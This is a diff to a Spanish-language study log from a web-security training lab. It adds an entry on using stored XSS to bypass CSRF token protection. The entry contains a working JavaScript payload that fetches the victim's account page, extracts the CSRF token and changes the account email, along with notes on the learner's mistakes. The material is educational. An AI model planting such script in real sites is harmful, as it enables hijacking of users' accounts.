@@ -1,6 +1,6 @@
 # Bitácora de Aprendizaje — DevSecOps Lab
 
-## 📍 Estado actual (actualizado: 2026-12-01)
+## 📍 Estado actual (actualizado: 2026-12-03)
 - **Módulo en curso:** XSS ▶️ → siguiente: **CSRF**
 - **Último lab:** Exploiting cross-site scripting to capture passwords (01-12)
 - **Progreso Fase 1:** SQLi ✅ · Access Control ✅ · Authentication ✅ · JWT ✅ · OAuth ✅ · XSS ▶️ · CSRF · SSRF · XXE
@@ -1441,3 +1441,47 @@ function hax() {
 **Patrón madre:** un ataque = canal de captura + canal de salida. Tenía la salida
 (self-POST, ya dominada) y me faltaba la captura; el fallo estaba en no distinguir
 las dos mitades.
+
+###  2026-03-12 — Lab: Exploiting XSS to bypass CSRF defenses
+**Módulo:** XSS · **Tipo:** Stored · **Contexto:** HTML body · **Defensa:** token CSRF (bypaseada vía XSS)
+
+**Objetivo:** cambiar el email de la víctima, formulario protegido por token CSRF.
+
+**Idea clave:** el script corre en la sesión de la víctima, así que puede leer el token
+legítimo y usarlo. El token del formulario de cambio de email no está en la página del
+comentario (donde cae el XSS), sino en /my-account. El script tiene que:
+  1. traerse /my-account con fetch y leer su HTML (response.text())
+  2. parsear ese HTML y extraer el campo csrf (DOMParser → getElementsByName)
+  3. POST a /my-account/change-email con ese token
+
+**Payload:**
+~~~html
+<script>
+fetch('/my-account')
+  .then(respuesta => respuesta.text())
+  .then(html => {
+    var doc   = new DOMParser().parseFromString(html, 'text/html');
+    var token = doc.getElementsByName('csrf')[0].value;
+    fetch('/my-account/change-email', {
+      method: 'POST',
+      body: 'email=carlos@gmail.com&csrf=' + token
+    });
+  });
+</script>
+~~~
+
+**Errores / aprendizajes:**
+1. Primer intento: ignoraba la respuesta del fetch y leía el token del DOM actual
+   (document.getElementsByName) → ese es el token del comentario, no el de /my-account.
+   El `document` global solo ve la página en curso.
+2. Asincronía: el POST debe ir DENTRO del .then, cuando ya tengo HTML y token; si no,
+   se lanza antes de que llegue nada.
+3. Para leer con getElements desde otra página hay que construir un documento nuevo a
+   partir del HTML traído (new DOMParser().parseFromString), no usar el document global.
+
+**Nota:** resolvió SIN Content-Type explícito; el endpoint lo aceptó. En otros contextos
+haría falta application/x-www-form-urlencoded.
+
+**Patrón madre:** un token CSRF solo protege si el atacante no puede leerlo. Con un XSS en
+la sesión de la víctima, cualquier token de cliente es legible → la protección CSRF por
+token no resiste a un XSS. XSS = game over.
